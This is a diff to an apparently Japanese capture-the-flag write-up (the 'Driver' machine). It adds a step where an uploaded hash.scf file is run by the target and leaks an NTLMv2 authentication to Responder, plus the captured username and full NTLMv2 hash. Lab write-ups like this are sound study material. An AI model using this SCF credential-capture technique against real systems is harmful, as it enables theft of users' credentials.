@@ -130,7 +130,13 @@ Command=ToggleDesktop
 
 ```
 Serverを動かしておいて、上記ファイルをサイトからhash.scfをDriverとしてアップロードする。
-hash.scfをアップロードすることで、Server側で自動実行され、
+hash.scfをアップロードすることで、Box側で自動実行され、responderにAuthが送信される。
+
+```text
+[SMB] NTLMv2 Client   : 10.10.11.106
+[SMB] NTLMv2 Username : DRIVER\tony
+[SMB] NTLMv2 Hash     : tony::DRIVER:04593f70656544ac:51A23C5FB34C76251F63459CA90F2B4B:01010000000000004AE67D317E1BD801062E514EB634E9A200000000020000000000000000000000
+```
 
 ### SMBに繋いでみる。
 ```text
